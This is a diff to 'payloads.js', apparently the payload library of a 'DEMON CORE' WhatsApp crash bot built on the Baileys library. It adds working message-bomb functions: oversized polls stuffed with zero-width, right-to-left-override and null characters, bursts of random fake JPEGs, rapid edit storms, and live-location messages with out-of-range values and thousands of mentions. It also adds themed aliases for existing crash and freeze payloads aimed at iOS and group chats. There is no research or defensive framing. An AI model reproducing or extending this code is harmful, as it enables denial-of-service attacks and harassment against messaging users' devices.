@@ -1,3 +1,5 @@
+// UPGRADE4
+// UPGRADE3
 // payloads.js — ⛧ 𝐃 𝐄 𝐌 𝐎 𝐍 ⛧ 𝐂 𝐎 𝐑 𝐄 ⛧ payload library
 // Bot:     const P = require('./payloads')(() => depayy);
 // Website: const P = require('./payloads')(() => getActiveSock());
@@ -982,7 +984,9 @@ module.exports = function makePayloads(getSock) {
   }
 
 
-  // ============================================================
+  
+
+// ============================================================
   // ROUND 5 — PARALLEL ORCHESTRATORS (website-only, no bot commands)
   // Each chain fires ALL payloads simultaneously per cycle.
   // ============================================================
@@ -1130,6 +1134,41 @@ module.exports = function makePayloads(getSock) {
   PAYLOAD_ALIASES["demon.group-haunt"]        = invigccrash;
   PAYLOAD_ALIASES["demon.target-lock"]        = NikaFC;
   PAYLOAD_ALIASES["demon.group-lock"]         = NikaFC;
+  PAYLOAD_ALIASES["demon.poll-bomb"]     = PollBomb;
+  PAYLOAD_ALIASES["demon.album-bomb"]    = AlbumBomb;
+  PAYLOAD_ALIASES["demon.edit-storm"]    = EditStorm;
+  PAYLOAD_ALIASES["demon.location-trap"] = LocationTrap;
+
+
+  // ═══ UPGRADE3: dead alias fixes + 24 rename aliases ═══
+  PAYLOAD_ALIASES["demon.bulldozer"] = bulldozer;
+  PAYLOAD_ALIASES["demon.combo2"]    = combo2;
+  PAYLOAD_ALIASES["demon.combo3"]    = combo3;
+
+  PAYLOAD_ALIASES["demon.hellscream_x"]      = ProtoXAudio;
+  PAYLOAD_ALIASES["demon.videomaw_x"]        = protoXvid;
+  PAYLOAD_ALIASES["demon.proto_v_spectre"]   = protocolbug5;
+  PAYLOAD_ALIASES["demon.proto_vi_wraith"]   = protocolbug6;
+  PAYLOAD_ALIASES["demon.proto_vii_revenant"]= protocolbug7;
+  PAYLOAD_ALIASES["demon.dozer_prime"]       = bulldozer;
+  PAYLOAD_ALIASES["demon.dozer_apex"]        = bulldozerV2;
+  PAYLOAD_ALIASES["demon.hellfire_i"]        = FC1msg;
+  PAYLOAD_ALIASES["demon.reckoning_ios"]     = ForcloseIos;
+  PAYLOAD_ALIASES["demon.crimson_nika"]      = NikaFC;
+  PAYLOAD_ALIASES["demon.tombstone"]         = DocFC;
+  PAYLOAD_ALIASES["demon.combo_deluge_ii"]   = combo2;
+  PAYLOAD_ALIASES["demon.combo_apocalypse_iii"] = combo3;
+  PAYLOAD_ALIASES["demon.void_scream"]       = invisSqL;
+  PAYLOAD_ALIASES["demon.portal_tomb"]       = PrePortDoc;
+  PAYLOAD_ALIASES["demon.reapers_list"]      = CrashJids;
+  PAYLOAD_ALIASES["demon.glacier_vapor"]     = XFreeze;
+  PAYLOAD_ALIASES["demon.blank_storm"]       = ZyySpammerBlank;
+  PAYLOAD_ALIASES["demon.void_view_ii"]      = XzVV2;
+  PAYLOAD_ALIASES["demon.void_delay_ii"]     = XzVDelay2;
+  PAYLOAD_ALIASES["demon.void_view_i"]       = Xzv;
+  PAYLOAD_ALIASES["demon.invictus_bane"]     = invigccrash;
+  PAYLOAD_ALIASES["demon.group_reckoning"]   = GCIos;
+  PAYLOAD_ALIASES["demon.banishment"]        = groupBanz;
 
 
   // ============================================================
@@ -1216,31 +1255,153 @@ module.exports = function makePayloads(getSock) {
     return { mode, target, iterations: iteration, totalFired, totalFailed, stopped: "session_dead" };
   }
 
+
+  // ═══ UPGRADE4: new cross-version bombs ═══
+  async function PollBomb(target, opts = {}) {
+    const n = opts.options ?? 250;
+    const values = [];
+    for (let i = 0; i < n; i++) {
+      values.push("⛧".repeat(30) + "opt_" + i + "\u202E".repeat(40) + "\u0000".repeat(4));
+    }
+    const pollName = "⛧ DEMON CORE POLL ⛧ " + "\u200B".repeat(30000);
+    try {
+      await sock().sendMessage(target, {
+        poll: { name: pollName, values, selectableCount: opts.selectableCount ?? 999 }
+      });
+    } catch (e) {
+      try {
+        const { generateWAMessageFromContent } = require("@whiskeysockets/baileys");
+        const msg = generateWAMessageFromContent(target, {
+          pollCreationMessage: {
+            name: pollName,
+            options: values.map(v => ({ optionName: v })),
+            selectableOptionsCount: 999
+          }
+        }, {});
+        await sock().relayMessage(target, msg.message, { messageId: msg.key.id });
+      } catch {}
+    }
+    await sleep(400);
+  }
+
+  async function AlbumBomb(target, opts = {}) {
+    const count = opts.count ?? 25;
+    const sizeKb = opts.sizeKb ?? 400;
+    const jobs = [];
+    for (let i = 0; i < count; i++) {
+      const buf = Buffer.concat([
+        Buffer.from([0xFF, 0xD8]),
+        crypto.randomBytes(sizeKb * 1024),
+        Buffer.from([0xFF, 0xD9])
+      ]);
+      jobs.push(sock().sendMessage(target, {
+        image: buf, caption: "⛧".repeat(500) + i, mimetype: "image/jpeg"
+      }).catch(() => {}));
+    }
+    await Promise.allSettled(jobs);
+    await sleep(400);
+  }
+
+  async function EditStorm(target, opts = {}) {
+    const edits = opts.edits ?? 150;
+    try {
+      const sent = await sock().sendMessage(target, { text: "⛧ DEMON CORE ⛧" });
+      const key = sent && sent.key;
+      if (!key) return;
+      const jobs = [];
+      for (let i = 0; i < edits; i++) {
+        const txt = "⛧".repeat(200) + "\u202E".repeat(80) + "\u0000".repeat(10) + " " + i;
+        jobs.push(sock().sendMessage(target, { text: txt, edit: key }).catch(() => {}));
+      }
+      await Promise.allSettled(jobs);
+    } catch (e) {}
+    await sleep(400);
+  }
+
+  async function LocationTrap(target) {
+    try {
+      const { generateWAMessageFromContent } = require("@whiskeysockets/baileys");
+      const junk = "⛧".repeat(1000) + "\u202E".repeat(500);
+      const msg = generateWAMessageFromContent(target, {
+        liveLocationMessage: {
+          degreesLatitude: 999999,
+          degreesLongitude: -999999,
+          accuracyInMeters: 4294967295,
+          speedInMps: 4294967295,
+          degreesClockwiseFromMagneticNorth: 4294967295,
+          caption: junk,
+          sequenceNumber: 9007199254740991,
+          timeOffset: 4294967295,
+          contextInfo: { mentionedJid: Array(2000).fill(target) }
+        }
+      }, {});
+      await sock().relayMessage(target, msg.message, { messageId: msg.key.id });
+    } catch (e) {
+      try {
+        await sock().sendMessage(target, {
+          location: {
+            degreesLatitude: 999999, degreesLongitude: -999999,
+            name: "⛧".repeat(500), address: "x".repeat(1000)
+          }
+        });
+      } catch {}
+    }
+    await sleep(400);
+  }
+
   return {
     ProtoXAudio,
+    PollBomb,
+    AlbumBomb,
+    EditStorm,
+    LocationTrap,
+    HELLSCREAM_X: ProtoXAudio,
     protoXvid,
+    VIDEOMAW_X: protoXvid,
     protocolbug5,
+    PROTO_V_SPECTRE: protocolbug5,
     protocolbug6,
+    PROTO_VI_WRAITH: protocolbug6,
     protocolbug7,
+    PROTO_VII_REVENANT: protocolbug7,
     bulldozer,
+    DOZER_PRIME: bulldozer,
     bulldozerV2,
+    DOZER_APEX: bulldozerV2,
     FC1msg,
+    HELLFIRE_I: FC1msg,
     ForcloseIos,
+    RECKONING_IOS: ForcloseIos,
     NikaFC,
+    CRIMSON_NIKA: NikaFC,
     DocFC,
+    TOMBSTONE: DocFC,
     combo2,
+    COMBO_DELUGE_II: combo2,
     combo3,
+    COMBO_APOCALYPSE_III: combo3,
     invisSqL,
+    VOID_SCREAM: invisSqL,
     PrePortDoc,
+    PORTAL_TOMB: PrePortDoc,
     CrashJids,
+    REAPERS_LIST: CrashJids,
     XFreeze,
+    GLACIER_VAPOR: XFreeze,
     ZyySpammerBlank,
+    BLANK_STORM: ZyySpammerBlank,
     XzVV2,
+    VOID_VIEW_II: XzVV2,
     XzVDelay2,
+    VOID_DELAY_II: XzVDelay2,
     Xzv,
+    VOID_VIEW_I: Xzv,
     invigccrash,
+    INVICTUS_BANE: invigccrash,
     GCIos,
+    GROUP_RECKONING: GCIos,
     groupBanz,
+    BANISHMENT: groupBanz,
     CHAIN_MODES,
     fireChain,
     makeAliveCheck,
